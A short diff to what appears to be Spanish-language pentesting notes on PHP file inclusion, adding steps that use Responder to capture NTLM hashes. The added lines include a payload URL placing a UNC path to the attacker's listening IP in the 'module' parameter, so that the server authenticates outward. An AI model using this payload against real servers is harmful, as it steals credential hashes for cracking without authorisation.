@@ -19,3 +19,9 @@ Codigo NO vulnerable:
 
 `include(‘pagina.php’);`
 
+Una vez detectada, podemos usar "Responder" para capturar el hash ntlm.
+Para esto tenemos que poner responder a la escucha, y en vistar la web para que se comunique con nuestro responder a la escucha.
+
+`https://example-site.com/?module=[IP responder]\loquesea`
+
+En ese momento puede capturar el hash para intentar ser desencriptado.
